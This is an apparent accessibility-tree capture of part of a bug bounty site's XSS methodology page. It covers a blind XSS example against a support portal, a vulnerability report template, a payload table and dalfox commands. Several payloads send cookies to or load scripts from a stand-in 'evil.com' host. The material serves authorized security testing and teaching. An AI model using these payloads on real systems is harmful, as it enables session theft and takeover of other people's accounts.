+                - code [ref=e1240]: 127.0.0.1"><script src="https://evil.com/xss.js"></script>
+        - paragraph [ref=e1241]:
+          - strong [ref=e1242]: "Step 4: Wait for execution"
+        - code [ref=e1244]:
+          - generic [ref=e1245]: "Blind XSS triggers when:"
+          - generic [ref=e1246]: "- Admin views support tickets"
+          - generic [ref=e1247]: "- Moderator checks user profiles"
+          - generic [ref=e1248]: "- Log viewer displays access logs"
+          - generic [ref=e1249]: "- Email client renders HTML emails"
+          - generic [ref=e1250]: "- PDF generator creates reports"
+          - generic [ref=e1251]: "- CSV exporter processes data"
+        - heading "Blind XSS Real Example" [level=3] [ref=e1252]
+        - paragraph [ref=e1253]:
+          - strong [ref=e1254]: "Target:"
+          - text: Company support portal
+        - paragraph [ref=e1255]:
+          - strong [ref=e1256]: "Step 1: Submit ticket"
+        - code [ref=e1258]:
+          - generic [ref=e1259]: "Name: <img src=x onerror=\"fetch('https://evil.com/steal?c='+document.cookie)\">"
+          - generic [ref=e1260]: "Email: attacker@evil.com"
+          - generic [ref=e1261]: "Message: I need help with my account"
+        - paragraph [ref=e1262]:
+          - strong [ref=e1263]: "Step 2: Support agent opens ticket"
+        - code [ref=e1265]:
+          - generic [ref=e1266]: 1. Agent logs into support dashboard
+          - generic [ref=e1267]: 2. Clicks on ticket
+          - generic [ref=e1268]: 3. Ticket details load
+          - generic [ref=e1269]: 4. Your payload executes
+          - generic [ref=e1270]: 5. Agent's session cookie sent to you
+        - paragraph [ref=e1271]:
+          - strong [ref=e1272]: "Step 3: Access support portal as admin"
+        - code [ref=e1274]:
+          - generic [ref=e1275]: 1. Use stolen cookie
+          - generic [ref=e1276]: 2. Access https://support.target.com/admin
+          - generic [ref=e1277]: 3. View all tickets, user data, internal notes
+          - generic [ref=e1278]: 4. Escalate privileges
+        - separator [ref=e1279]
+        - heading "Reporting & Validation" [level=2] [ref=e1280]
+        - heading "How to Write a Professional Report" [level=3] [ref=e1281]
+        - paragraph [ref=e1282]:
+          - strong [ref=e1283]: "Template:"
+        - code [ref=e1285]:
+          - generic [ref=e1286]: "# XSS Vulnerability Report"
+          - generic [ref=e1287]: "## Title"
+          - generic [ref=e1288]: Reflected Cross-Site Scripting (XSS) in [parameter name] parameter
+          - generic [ref=e1289]: "## Severity"
+          - generic [ref=e1290]: "High (CVSS 3.1: 7.4/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:L/A:L)"
+          - generic [ref=e1291]: "## Affected URL"
+          - generic [ref=e1292]: https://target.com/page.php?param=value
+          - generic [ref=e1293]: "## Description"
+          - generic [ref=e1294]: The application fails to properly sanitize user input in the [parameter] parameter, allowing attackers to inject and execute arbitrary JavaScript code in victims' browsers.
+          - generic [ref=e1295]: "## Proof of Concept"
+          - generic [ref=e1296]: "### Step 1: Initial request"
+          - generic [ref=e1297]: GET /page.php?param=<script>alert(1)</script> HTTP/1.1
+          - generic [ref=e1298]: "Host: target.com"
+          - generic [ref=e1299]: "### Step 2: Response (showing unescaped output)"
+          - generic [ref=e1300]: HTTP/1.1 200 OK
+          - generic [ref=e1301]: "Content-Type: text/html"
+          - generic [ref=e1302]: <div class="result">
+          - generic [ref=e1303]: <script>alert(1)</script>
+          - generic [ref=e1304]: </div>
+          - generic [ref=e1305]: "### Step 3: Executed alert"
+          - generic [ref=e1306]: "[Screenshot showing alert box]"
+          - generic [ref=e1307]: "## Impact"
+          - generic [ref=e1308]: "- Session hijacking"
+          - generic [ref=e1309]: "- Credential theft"
+          - generic [ref=e1310]: "- CSRF bypass"
+          - generic [ref=e1311]: "- Data exfiltration"
+          - generic [ref=e1312]: "- Defacement"
+          - generic [ref=e1313]: "## Exploit URL"
+          - generic [ref=e1314]: https://target.com/page.php?param=<script>fetch('https://evil.com/steal?c='%2Bdocument.cookie)</script>
+          - generic [ref=e1315]: "## Remediation"
+          - generic [ref=e1316]: 1. Use context-appropriate output encoding
+          - generic [ref=e1317]: 2. Implement Content Security Policy (CSP)
+          - generic [ref=e1318]: 3. Use HttpOnly and Secure flags for cookies
+          - generic [ref=e1319]: 4. Validate and sanitize input
+          - generic [ref=e1320]: "## References"
+          - generic [ref=e1321]: "- OWASP XSS Prevention Cheat Sheet"
+          - generic [ref=e1322]: "- CWE-79: Improper Neutralization of Input During Web Page Generation"
+        - heading "Validation Checklist" [level=3] [ref=e1323]
+        - paragraph [ref=e1324]:
+          - strong [ref=e1325]: "Before reporting, confirm:"
+        - list [ref=e1326]:
+          - listitem [ref=e1327]:
+            - checkbox [disabled] [ref=e1328]
+            - text: Payload executes in victim’s browser
+          - listitem [ref=e1329]:
+            - checkbox [disabled] [ref=e1330]
+            - text: Not a self-XSS (requires user interaction)
+          - listitem [ref=e1331]:
+            - checkbox [disabled] [ref=e1332]
+            - text: Not a false positive (WAF showing block page)
+          - listitem [ref=e1333]:
+            - checkbox [disabled] [ref=e1334]
+            - text: Works in different browsers
+          - listitem [ref=e1335]:
+            - checkbox [disabled] [ref=e1336]
+            - text: Documented with screenshot
+          - listitem [ref=e1337]:
+            - checkbox [disabled] [ref=e1338]
+            - text: Created minimal PoC
+        - heading "Tools for Recording" [level=3] [ref=e1339]
+        - paragraph [ref=e1340]:
+          - strong [ref=e1341]: "Screenshot tools:"
+        - code [ref=e1343]:
+          - generic [ref=e1344]: "# Take screenshot of alert"
+          - generic [ref=e1345]: gnome-screenshot -a
+          - generic [ref=e1346]: "# or use Firefox dev tools screenshot feature"
+        - paragraph [ref=e1347]:
+          - strong [ref=e1348]: "Request recording:"
+        - code [ref=e1350]:
+          - generic [ref=e1351]: "# Save Burp request"
+          - generic [ref=e1352]: Right-click request -> Save item
+          - generic [ref=e1353]: "# Use curl for reproducible PoC"
+          - generic [ref=e1354]: curl "http://target.com/page.php?param=<script>alert(1)</script>" -v
+        - separator [ref=e1355]
+        - heading "Quick Reference Card" [level=2] [ref=e1356]
+        - heading "When to Test What" [level=3] [ref=e1357]
+        - table [ref=e1358]:
+          - rowgroup [ref=e1359]:
+            - row "Situation Where to Inject Payload" [ref=e1360]:
+              - columnheader "Situation" [ref=e1361]
+              - columnheader "Where to Inject" [ref=e1362]
+              - columnheader "Payload" [ref=e1363]
+          - rowgroup [ref=e1364]:
+            - row "URL has parameters ?param= <script>alert(1)</script>" [ref=e1365]:
+              - cell "URL has parameters" [ref=e1366]
+              - cell "?param=" [ref=e1367]:
+                - code [ref=e1368]: "?param="
+              - cell "<script>alert(1)</script>" [ref=e1369]:
+                - code [ref=e1370]: <script>alert(1)</script>
+            - row "Search box Input field \"><svg/onload=alert(1)>" [ref=e1371]:
+              - cell "Search box" [ref=e1372]
+              - cell "Input field" [ref=e1373]
+              - cell "\"><svg/onload=alert(1)>" [ref=e1374]:
+                - code [ref=e1375]: "\"><svg/onload=alert(1)>"
+            - row "Contact form All fields <img src=x onerror=fetch('URL')>" [ref=e1376]:
+              - cell "Contact form" [ref=e1377]
+              - cell "All fields" [ref=e1378]
+              - cell "<img src=x onerror=fetch('URL')>" [ref=e1379]:
+                - code [ref=e1380]: <img src=x onerror=fetch('URL')>
+            - row "File upload Filename \"><img src=x onerror=alert(1)>.png" [ref=e1381]:
+              - cell "File upload" [ref=e1382]
+              - cell "Filename" [ref=e1383]
+              - cell "\"><img src=x onerror=alert(1)>.png" [ref=e1384]:
+                - code [ref=e1385]: "\"><img src=x onerror=alert(1)>.png"
+            - row "User-Agent Header <script src=\"https://evil.com/xss.js\"></script>" [ref=e1386]:
+              - cell "User-Agent" [ref=e1387]
+              - cell "Header" [ref=e1388]
+              - cell "<script src=\"https://evil.com/xss.js\"></script>" [ref=e1389]:
+                - code [ref=e1390]: <script src="https://evil.com/xss.js"></script>
+            - 'row "JSON API JSON values {\"name\":\"<script>alert(1)</script>\"}" [ref=e1391]':
+              - cell "JSON API" [ref=e1392]
+              - cell "JSON values" [ref=e1393]
+              - 'cell "{\"name\":\"<script>alert(1)</script>\"}" [ref=e1394]':
+                - code [ref=e1395]: "{\"name\":\"<script>alert(1)</script>\"}"
+            - row "Profile page Bio/description <svg/onload=alert(1)>" [ref=e1396]:
+              - cell "Profile page" [ref=e1397]
+              - cell "Bio/description" [ref=e1398]
+              - cell "<svg/onload=alert(1)>" [ref=e1399]:
+                - code [ref=e1400]: <svg/onload=alert(1)>
+            - row "Comment section Comment text <script>alert(1)</script>" [ref=e1401]:
+              - cell "Comment section" [ref=e1402]
+              - cell "Comment text" [ref=e1403]
+              - cell "<script>alert(1)</script>" [ref=e1404]:
+                - code [ref=e1405]: <script>alert(1)</script>
+        - heading "Tool Quick Commands" [level=3] [ref=e1406]
+        - code [ref=e1408]:
+          - generic [ref=e1409]: "# Fast single URL test"
+          - generic [ref=e1410]: dalfox url "http://target.com/page.php?param=1"
+          - generic [ref=e1411]: "# Batch test from file"
+          - generic [ref=e1412]: cat urls.txt | dalfox pipe -b https://blind.xss.ht
+          - generic [ref=e1413]: "# Extract parameters and test"
+          - generic [ref=e1414]: echo "target.com" | waybackurls | grep "=" | Gxss | dalfox pipe
+          - generic [ref=e1415]: "# Burp Suite workflow"
+          - generic [ref=e1416]: 1. Intercept -> Send to Repeater
+          - generic [ref=e1417]: 2. Modify parameter
+          - generic [ref=e1418]: 3. Check Render tab
+          - generic [ref=e1419]: 4. Send to Intruder for fuzzing
+        - heading "Success Indicators" [level=3] [ref=e1420]
+        - paragraph [ref=e1421]:
+          - strong [ref=e1422]: "You found XSS when:"
+        - list [ref=e1423]:
+          - listitem [ref=e1424]: Alert box appears
+          - listitem [ref=e1425]: Console shows executed code
+          - listitem [ref=e1426]: Network request sent to your server
+          - listitem [ref=e1427]: Page content changes
+          - listitem [ref=e1428]: Cookie appears in your logs
+          - listitem [ref=e1429]: JavaScript error messages appear
+        - paragraph [ref=e1430]:
+          - strong [ref=e1431]: "Common false positives:"
+        - list [ref=e1432]:
+          - listitem [ref=e1433]: Alert executes but parameter is URL encoded (won’t execute in real browser)
+          - listitem [ref=e1434]: WAF block page appears
+          - listitem [ref=e1435]: Alert only works in your browser (self-XSS)
+          - listitem [ref=e1436]: Payload only works in developer console
+        - separator [ref=e1437]
+        - paragraph [ref=e1438]:
+          - emphasis [ref=e1439]: "Remember: Always obtain proper authorization before testing. This methodology is for authorized security assessments and bug bounty programs only."
+      - link "← Back to methodologies" [ref=e1441] [cursor=pointer]:
+        - /url: /methodologies
+  - contentinfo [ref=e1442]:
+    - generic [ref=e1444]:
+      - generic [ref=e1445]:
+        - generic [ref=e1446]: 🛡️
+        - generic [ref=e1447]: Bug Bounty Knowledge Base
+      - generic [ref=e1448]:
+        - link "Source Repo ↗" [ref=e1449] [cursor=pointer]:
+          - /url: https://github.com/aw-junaid/bug-bounty
+        - generic [ref=e1450]: •
+        - generic [ref=e1451]: For authorized testing only
+  - generic [ref=e1454]:
+    - button "Menu" [ref=e1455]:
+      - img [ref=e1457]
+      - generic: Menu
+    - button "Inspect" [ref=e1461]:
+      - img [ref=e1463]
+      - generic: Inspect
+    - button "Audit" [ref=e1465]:
+      - generic [ref=e1466]:
+        - img [ref=e1467]
+        - img [ref=e1470]
+      - generic: Audit
+    - button "Settings" [ref=e1473]:
+      - img [ref=e1475]
+      - generic: Settings
